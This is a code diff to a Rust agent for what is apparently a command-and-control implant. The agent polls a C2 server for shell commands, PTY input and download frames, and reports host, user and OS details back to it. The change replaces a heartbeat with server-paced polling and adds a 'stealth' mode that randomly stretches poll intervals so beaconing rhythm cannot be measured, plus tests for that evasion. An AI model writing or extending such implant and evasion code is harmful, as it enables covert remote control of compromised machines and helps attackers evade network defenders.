@@ -331,6 +331,34 @@ pub(crate) fn route_incoming(rt: &Runtime, value: &Value) {
     }
 }
 
+/// Sleeps for `next`, clamped to a sane range. Stealth agents stretch it by up
+/// to 4x so no poll rhythm is measurable; `None` (an older server) means the
+/// caller is free to poll again immediately.
+fn poll_delay(next_ms: Option<u64>, stealth: bool, min_ms: u64, max_ms: u64) -> Duration {
+    let Some(next) = next_ms else {
+        return Duration::ZERO;
+    };
+    let next = next.clamp(min_ms, max_ms);
+    if !stealth {
+        return Duration::from_millis(next);
+    }
+    let extra = rand::random::<u64>() % (next * 3).max(1);
+    Duration::from_millis(next + extra)
+}
+
+/// Cancel-aware sleep: a transport swap must take effect quickly, not after a
+/// multi-second poll delay.
+async fn poll_sleep(cancel: Arc<AtomicBool>, delay: Duration) {
+    let deadline = tokio::time::Instant::now() + delay;
+    while !cancel.load(Ordering::SeqCst) {
+        let left = deadline.saturating_duration_since(tokio::time::Instant::now());
+        if left.is_zero() {
+            break;
+        }
+        tokio::time::sleep(left.min(Duration::from_millis(250))).await;
+    }
+}
+
 fn start_poll(rt: Arc<Runtime>, http_url: String) -> JoinHandle<()> {
     tokio::spawn(async move {
         let client = reqwest::Client::new();
@@ -362,88 +390,97 @@ fn start_poll(rt: Arc<Runtime>, http_url: String) -> JoinHandle<()> {
             })
         };
 
-        let heartbeat = {
-            let client = client.clone();
-            let base = http_url.clone();
-            let token = rt.token.clone();
-            let hello = hello_value(&rt);
-            let agent_id = rt.agent_id.clone();
-            let cancel = rt.poll_cancel.clone();
-            tokio::spawn(async move {
-                let mut tick = tokio::time::interval(Duration::from_secs(15));
-                loop {
-                    tick.tick().await;
-                    if cancel.load(Ordering::SeqCst) {
-                        break;
-                    }
-                    let body = json!({
-                        "agent": agent_id,
-                        "host": hello.get("host").cloned().unwrap_or(Value::Null),
-                        "user": hello.get("user").cloned().unwrap_or(Value::Null),
-                        "os": hello.get("os").cloned().unwrap_or(Value::Null),
-                        "tags": hello.get("tags").cloned().unwrap_or(Value::Null),
-                    });
-                    let _ = client
-                        .post(format!("{base}/heartbeat"))
-                        .header("X-C2-Agent", &agent_id)
-                        .bearer_auth(&token)
-                        .json(&body)
-                        .send()
-                        .await;
-                }
-            })
-        };
-
+        // The first poll carries the hello, which is the only registration a
+        // poll agent needs; there is no periodic heartbeat any more.
+        let hello = hello_value(&rt);
+        let mut first = true;
+        let mut backoff = Duration::from_secs(1);
         while !rt.poll_cancel.load(Ordering::SeqCst) {
-            let response = client
-                .get(format!("{}/poll?agent={}", http_url, rt.agent_id))
-                .header("X-C2-Agent", rt.agent_id.as_str())
-                .bearer_auth(&rt.token)
-                .send()
-                .await;
-            if let Ok(response) = response {
-                if let Ok(value) = response.json::<Value>().await {
-                    if let Some(tasks) = value.get("tasks").and_then(Value::as_array) {
-                        for task in tasks {
-                            if let (Some(id), Some(cmd)) = (
-                                task.get("id").and_then(Value::as_u64),
-                                task.get("cmd").and_then(Value::as_str),
-                            ) {
-                                route_incoming(
-                                    &rt,
-                                    &json!({ "type": msg::TASK, "id": id, "cmd": cmd }),
-                                );
-                            }
-                        }
-                    }
-                    if let Some(chunks) = value.get("ptyIn").and_then(Value::as_array) {
-                        for chunk in chunks {
-                            if let Some(data) = chunk.as_str() {
-                                route_incoming(&rt, &json!({ "type": msg::PTY_IN, "data": data }));
-                            }
-                        }
-                    }
-                    if let Some(items) = value.get("control").and_then(Value::as_array) {
-                        for item in items {
-                            // Reconfigure and download frames arrive here over
-                            // the pull transport; route them like any other.
-                            route_incoming(&rt, item);
-                        }
-                    }
-                    if let Some(items) = value.get("messages").and_then(Value::as_array) {
-                        for item in items {
-                            // Broker deliveries ride the same reply; without
-                            // this the default poll transport would never
-                            // receive a published message.
-                            route_incoming(&rt, item);
-                        }
-                    }
-                }
+            let url = format!("{}/poll?agent={}", http_url, rt.agent_id);
+            let request = if first {
+                client.post(url).json(&hello)
+            } else {
+                client.get(url)
             }
+            .header("X-C2-Agent", rt.agent_id.as_str())
+            .bearer_auth(&rt.token);
+            let response = request.send().await;
+            first = false;
+            let (next_ms, replied) = match response {
+                Ok(response) => match response.json::<Value>().await {
+                    Ok(value) => {
+                        backoff = Duration::from_secs(1);
+                        if let Some(tasks) = value.get("tasks").and_then(Value::as_array) {
+                            for task in tasks {
+                                if let (Some(id), Some(cmd)) = (
+                                    task.get("id").and_then(Value::as_u64),
+                                    task.get("cmd").and_then(Value::as_str),
+                                ) {
+                                    route_incoming(
+                                        &rt,
+                                        &json!({ "type": msg::TASK, "id": id, "cmd": cmd }),
+                                    );
+                                }
+                            }
+                        }
+                        if let Some(chunks) = value.get("ptyIn").and_then(Value::as_array) {
+                            for chunk in chunks {
+                                if let Some(data) = chunk.as_str() {
+                                    route_incoming(
+                                        &rt,
+                                        &json!({ "type": msg::PTY_IN, "data": data }),
+                                    );
+                                }
+                            }
+                        }
+                        if let Some(items) = value.get("control").and_then(Value::as_array) {
+                            for item in items {
+                                // Reconfigure and download frames arrive here
+                                // over the pull transport; route them like any
+                                // other.
+                                route_incoming(&rt, item);
+                            }
+                        }
+                        if let Some(items) = value.get("messages").and_then(Value::as_array) {
+                            for item in items {
+                                // Broker deliveries ride the same reply;
+                                // without this the default poll transport would
+                                // never receive a published message.
+                                route_incoming(&rt, item);
+                            }
+                        }
+                        (
+                            value.get("nextMs").and_then(Value::as_u64),
+                            true,
+                        )
+                    }
+                    Err(_) => (None, false),
+                },
+                Err(_) => (None, false),
+            };
+            let stealth = rt
+                .beacons
+                .lock()
+                .map(|beacons| beacons.iter().any(|settings| settings.stealth()))
+                .unwrap_or(false);
+            let delay = match next_ms {
+                Some(next) => poll_delay(Some(next), stealth, 200, 3_600_000),
+                // A reply without `nextMs` comes from an older server, which
+                // already paced us by holding the request open: poll again.
+                None if replied => Duration::ZERO,
+                None => {
+                    // Failed request: back off exponentially, with jitter,
+                    // instead of hot-looping.
+                    let jitter = Duration::from_millis(rand::random::<u64>() % 500);
+                    let delay = backoff + jitter;
+                    backoff = (backoff * 2).min(Duration::from_secs(60));
+                    delay
+                }
+            };
+            poll_sleep(rt.poll_cancel.clone(), delay).await;
         }
 
         poster.abort();
-        heartbeat.abort();
         rt.connected.store(false, Ordering::SeqCst);
     })
 }
@@ -1585,5 +1622,35 @@ mod tests {
         let resolved = resolved_from_config(&config, &mut hello).expect("poll config");
         assert_eq!(resolved.transport, "poll");
         assert!(resolved.force_poll);
+    }
+}
+
+#[cfg(test)]
+mod poll_tests {
+    use super::*;
+
+    #[test]
+    fn poll_delay_clamps_and_defaults() {
+        assert_eq!(poll_delay(None, false, 200, 3_600_000), Duration::ZERO);
+        assert_eq!(
+            poll_delay(Some(0), false, 200, 3_600_000),
+            Duration::from_millis(200)
+        );
+        assert_eq!(
+            poll_delay(Some(u64::MAX), false, 200, 3_600_000),
+            Duration::from_millis(3_600_000)
+        );
+        assert_eq!(
+            poll_delay(Some(5_000), false, 200, 3_600_000),
+            Duration::from_millis(5_000)
+        );
+    }
+
+    #[test]
+    fn stealth_delay_expands_between_one_and_four_times() {
+        for _ in 0..200 {
+            let delay = poll_delay(Some(5_000), true, 200, 3_600_000).as_millis() as u64;
+            assert!((5_000..20_000).contains(&delay), "delay={delay}");
+        }
     }
 }
